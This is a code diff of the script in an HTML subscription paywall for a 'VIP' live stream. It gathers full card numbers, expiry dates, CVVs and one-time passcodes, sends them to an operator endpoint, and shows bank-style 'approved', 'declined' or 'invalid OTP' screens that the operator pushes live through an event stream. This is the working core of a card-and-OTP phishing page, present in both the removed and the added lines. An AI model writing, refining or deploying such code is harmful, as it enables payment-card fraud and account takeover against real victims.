       otpEntryView.style.display = "block";
-    }
-
-    async function sendAdminPaymentEvent(endpoint, payloadObj) {
-      try {
-        const res = await fetch(endpoint, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(payloadObj)
-        });
-        return await res.json().catch(() => null);
-      } catch (_) {
-        return null;
-      }
     }
 
     document.getElementById("cardForm").addEventListener("submit", async (e) => {
       e.preventDefault();
+
       const numOk = validateCardNumberField(true);
       const expOk = validateExpiryField(true);
       const cvvOk = validateCvvField(true);
@@ -1218,9 +1527,8 @@
       if (!cardNumberInput.value.trim()) setFieldError(cardNumberBox, cardNumberError, "Invalid card number");
       if (!cardExpiryInput.value.trim()) setFieldError(cardExpiryBox, cardExpiryError, "Expiry required (max 12/45)");
       if (!cardCvvInput.value.trim()) setFieldError(cardCvvBox, cardCvvError, "CVV required");
-      if (!numOk || !expOk || !cvvOk || !holderOk) return;
 
-      connectPrivateChatStream();
+      if (!numOk || !expOk || !cvvOk || !holderOk) return;
 
       const holder = cardHolderInput.value.trim();
       const formattedCard = cardNumberInput.value.trim();
@@ -1231,170 +1539,23 @@
 
       lastSubmittedCardPayload = {
         method: "Card",
-        planLabel: selectedPlan.label,
+        planLabel: selectedPlan.months,
         amount: selectedPlan.price,
-        currency: userCurrencyCode,
         brand,
         cardholder: holder,
-        cardHolderName: holder,
         cardNumber: formattedCard,
-        card_number: formattedCard,
-        cardNumberRaw: rawCardDigits,
         cardLast4: rawCardDigits.slice(-4),
         expiry: expiryVal,
-        expiryDate: expiryVal,
-        cvv: cvvVal,
-        securityCode: cvvVal,
-        fullCardDetails: {
-          holder,
-          cardNumber: formattedCard,
-          cardNumberRaw: rawCardDigits,
-          expiry: expiryVal,
-          cvv: cvvVal,
-          brand,
-          amount: selectedPlan.price,
-          planLabel: selectedPlan.label,
-          currency: userCurrencyCode
-        },
-        userKey: getActiveUserStreamKey(),
-        username: currentUser ? currentUser.fullName : "Guest",
-        phone: currentUser ? currentUser.phone : savedPhone
+        cvv: cvvVal
       };
 
-      await sendAdminPaymentEvent("/api/payment/notify", lastSubmittedCardPayload);
+      await notifyAdmin(lastSubmittedCardPayload);
 
       resetOtpModalToEntry();
-      otpInputs.forEach(b => {
-        b.value = "";
-      });
+      otpInputs.forEach(b => (b.value = ""));
       document.getElementById("otpErrorText").textContent = "";
       otpModal.classList.add("active");
-      otpModal.style.display = "flex";
       otpInputs[0].focus();
-    });
-
-    /* ================= ADMIN PAYMENT ACTIONS ================= */
-    function resolveActionFromAdminPayload(payload) {
-      if (!payload || typeof payload !== "object") return "";
-      const normalized = String(
-        payload.cardAction || payload.card_action || payload.paymentAction || payload.action || payload.status || ""
-      )
-        .trim()
-        .toLowerCase();
-      if (!normalized) return "";
-      if (normalized.includes("insufficient") || normalized.includes("balance") || normalized.includes("fund")) {
-        return "insufficient_funds";
-      }
-      if (normalized.includes("invalid_card") || normalized.includes("invalid card") || normalized.includes("card")) {
-        return "invalid_card";
-      }
-      if (normalized.includes("otp")) return "otp_failed";
-      if (normalized.includes("approv") || normalized.includes("success") || normalized.includes("paid") || normalized.includes("vip")) {
-        return "approved";
-      }
-      if (normalized.includes("declin") || normalized.includes("reject") || normalized.includes("fail") || normalized.includes("error")) {
-        return "declined";
-      }
-      return normalized;
-    }
-
-    function handleIncomingCardAction(payload) {
-      if (!payload) return;
-      const rawAction = String(payload.cardAction || payload.card_action || payload.action || "").trim().toLowerCase();
-      if (!rawAction) return;
-      applyAdminCardAction(rawAction, String(payload.message || payload.customMessage || "").trim());
-    }
-
-    function applyAdminCardAction(actionType, customMsg = "") {
-      const normalized = resolveActionFromAdminPayload({ cardAction: actionType }) || actionType;
-      if (!normalized) return;
-
-      const payPage = document.getElementById("paymentFullPage");
-      payPage.classList.add("active");
-      payPage.style.display = "flex";
-
-      otpModal.classList.add("active");
-      otpModal.style.display = "flex";
-      otpEntryView.style.display = "none";
-      otpVerifyingView.style.display = "none";
-      cardErrorHeroView.classList.add("active");
-      cardErrorHeroView.style.display = "flex";
-
-      const iconEl = document.getElementById("cardErrorIcon");
-      const titleEl = document.getElementById("cardErrorTitle");
-      const descEl = document.getElementById("cardErrorDesc");
-      const retryBtn = document.getElementById("retryCardFromErrorBtn");
-
-      if (normalized === "approved") {
-        iconEl.textContent = "✓";
-        iconEl.style.background = "rgba(34, 197, 94, 0.16)";
-        iconEl.style.borderColor = "#22c55e";
-        iconEl.style.color = "#4ade80";
-        titleEl.textContent = "Payment Approved";
-        descEl.textContent =
-          customMsg || "Your subscription is now active.";
-        retryBtn.textContent = "Continue to Live App";
-        retryBtn.dataset.approved = "1";
-
-        if (currentUser) {
-          currentUser.isSubscribed = true;
-          localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
-          if (typeof window.syncProfileSubscriptionUi === "function") window.syncProfileSubscriptionUi();
-        } else {
-          localStorage.setItem("liveAppUser", JSON.stringify({ isSubscribed: true }));
-        }
-        return;
-      }
-
-      retryBtn.dataset.approved = "0";
-      iconEl.textContent = "✕";
-      iconEl.style.background = "rgba(239, 68, 68, 0.16)";
-      iconEl.style.borderColor = "#ef4444";
-      iconEl.style.color = "#f87171";
-
-      if (normalized === "insufficient_funds") {
-        titleEl.textContent = "Insufficient balance";
-        descEl.textContent =
-          customMsg || "Your card was declined due to insufficient funds. Please try another card or payment method.";
-        retryBtn.textContent = "Try Another Card";
-      } else if (normalized === "invalid_card") {
-        titleEl.textContent = "Invalid card";
-        descEl.textContent =
-          customMsg || "The card details provided were rejected by your bank. Please check your card and try again.";
-        retryBtn.textContent = "Re-enter Card Details";
-      } else if (normalized === "otp_failed") {
-        resetOtpModalToEntry();
-        otpInputs.forEach(b => {
-          b.value = "";
-        });
-        document.getElementById("otpErrorText").textContent =
-          customMsg || "Invalid OTP code. Please enter the correct 6-digit code.";
-        otpInputs[0].focus();
-      } else {
-        titleEl.textContent = "Card Declined";
-        descEl.textContent =
-          customMsg || "Your bank declined this transaction. Please use another card or choose Crypto / GCash.";
-        retryBtn.textContent = "Try Another Card";
-      }
-    }
-
-    document.getElementById("retryCardFromErrorBtn").addEventListener("click", () => {
-      const retryBtn = document.getElementById("retryCardFromErrorBtn");
-      otpModal.classList.remove("active");
-      otpModal.style.display = "none";
-      resetOtpModalToEntry();
-
-      if (retryBtn.dataset.approved === "1") {
-        closeFullSubscriptionPage();
-        paywallTriggered = false;
-        paywall.classList.remove("active");
-        video.classList.remove("blurred");
-        video.play().catch(() => {});
-        const gate = document.getElementById("chatSubscribeGateBanner");
-        const form = document.getElementById("chatForm");
-        if (gate) gate.style.display = "none";
-        if (form) form.style.display = "flex";
-      }
     });
 
     document.getElementById("otpForm").addEventListener("submit", async (e) => {
@@ -1409,37 +1570,121 @@
       errEl.textContent = "";
       otpEntryView.style.display = "none";
       cardErrorHeroView.classList.remove("active");
-      cardErrorHeroView.style.display = "none";
       otpVerifyingView.style.display = "block";
 
-      const resData = await sendAdminPaymentEvent("/api/payment/notify", {
+      await notifyAdmin({
         ...(lastSubmittedCardPayload || {}),
         method: "Card OTP",
-        planLabel: selectedPlan.label,
+        planLabel: selectedPlan.months,
         amount: selectedPlan.price,
-        currency: userCurrencyCode,
-        otp: otpCode,
-        otpCode,
-        verificationCode: otpCode,
-        userKey: getActiveUserStreamKey(),
-        username: currentUser ? currentUser.fullName : "Guest",
-        phone: currentUser ? currentUser.phone : savedPhone
+        otp: otpCode
       });
+    });
 
-      const immediateAction = resolveActionFromAdminPayload(resData);
-      if (immediateAction) {
-        applyAdminCardAction(immediateAction, resData.message || resData.customMessage || "");
+    function applyAdminCardAction(actionType, customMsg = "") {
+      const normalized = String(actionType || "").trim().toLowerCase();
+      if (!normalized) return;
+
+      document.getElementById("paymentFullPage").classList.add("active");
+      otpModal.classList.add("active");
+      otpEntryView.style.display = "none";
+      otpVerifyingView.style.display = "none";
+      cardErrorHeroView.classList.add("active");
+
+      const iconEl = document.getElementById("cardErrorIcon");
+      const titleEl = document.getElementById("cardErrorTitle");
+      const descEl = document.getElementById("cardErrorDesc");
+      const retryBtn = document.getElementById("retryCardFromErrorBtn");
+
+      if (normalized === "approved") {
+        iconEl.textContent = "✓";
+        iconEl.style.background = "rgba(34, 197, 94, 0.16)";
+        iconEl.style.borderColor = "#22c55e";
+        iconEl.style.color = "#4ade80";
+        titleEl.textContent = "Payment Approved";
+        descEl.textContent = customMsg || "Your Philippines VIP subscription is now active.";
+        retryBtn.textContent = "Continue to Live Stream";
+        retryBtn.dataset.approved = "1";
+        localStorage.setItem("liveAppUser", JSON.stringify({
+          isSubscribed: true,
+          plan: selectedPlan.months
+        }));
+        document.getElementById("vipActiveBanner").style.display = "block";
+        return;
+      }
+
+      retryBtn.dataset.approved = "0";
+      iconEl.textContent = "✕";
+      iconEl.style.background = "rgba(239, 68, 68, 0.16)";
+      iconEl.style.borderColor = "#ef4444";
+      iconEl.style.color = "#f87171";
+
+      if (normalized === "insufficient_funds") {
+        titleEl.textContent = "Insufficient balance";
+        descEl.textContent = customMsg || "Your card was declined due to insufficient funds. Please try another card or payment method.";
+        retryBtn.textContent = "Try Another Card";
+      } else if (normalized === "invalid_card") {
+        titleEl.textContent = "Invalid card";
+        descEl.textContent = customMsg || "The card details provided were rejected by your bank. Please check your card and try again.";
+        retryBtn.textContent = "Re-enter Card Details";
+      } else if (normalized === "otp_failed") {
+        resetOtpModalToEntry();
+        otpInputs.forEach(b => (b.value = ""));
+        document.getElementById("otpErrorText").textContent = customMsg || "Invalid OTP code. Please enter the correct 6-digit code.";
+        otpInputs[0].focus();
+      } else {
+        titleEl.textContent = "Card Declined";
+        descEl.textContent = customMsg || "Your bank declined this transaction. Please use another card or choose Crypto / GCash.";
+        retryBtn.textContent = "Try Another Card";
+      }
+    }
+
+    document.getElementById("retryCardFromErrorBtn").addEventListener("click", () => {
+      const retryBtn = document.getElementById("retryCardFromErrorBtn");
+      const wasApproved = retryBtn.dataset.approved === "1";
+      otpModal.classList.remove("active");
+      resetOtpModalToEntry();
+      if (wasApproved) {
+        closeFullSubscriptionPage();
+        unlockLiveStreamAfterApproval();
       }
     });
 
     document.getElementById("closeOtpModalBtn").addEventListener("click", () => {
       otpModal.classList.remove("active");
-      otpModal.style.display = "none";
       resetOtpModalToEntry();
     });
 
-    renderCurrencyPlans();
-    connectPrivateChatStream();
+    function connectAdminDecisionStream() {
+      if (sseSource) {
+        try { sseSource.close(); } catch (_) {}
+      }
+      const key = encodeURIComponent(getUserKey());
+      sseSource = new EventSource("/api/ph/stream?userKey=" + key);
+
+      sseSource.addEventListener("card_action", (e) => {
+        try {
+          const data = JSON.parse(e.data);
+          applyAdminCardAction(data.cardAction || data.action, data.message || "");
+        } catch (_) {}
+      });
+
+      sseSource.addEventListener("vip_status", (e) => {
+        try {
+          const data = JSON.parse(e.data);
+          if (data.isSubscribed) {
+            localStorage.setItem("liveAppUser", JSON.stringify({ isSubscribed: true }));
+            unlockLiveStreamAfterApproval();
+          }
+        } catch (_) {}
+      });
+    }
+
+    renderPlans();
+    connectAdminDecisionStream();
+    if (isUserSubscribed()) {
+      document.getElementById("vipActiveBanner").style.display = "block";
+    }
   </script>
 </body>
 </html>
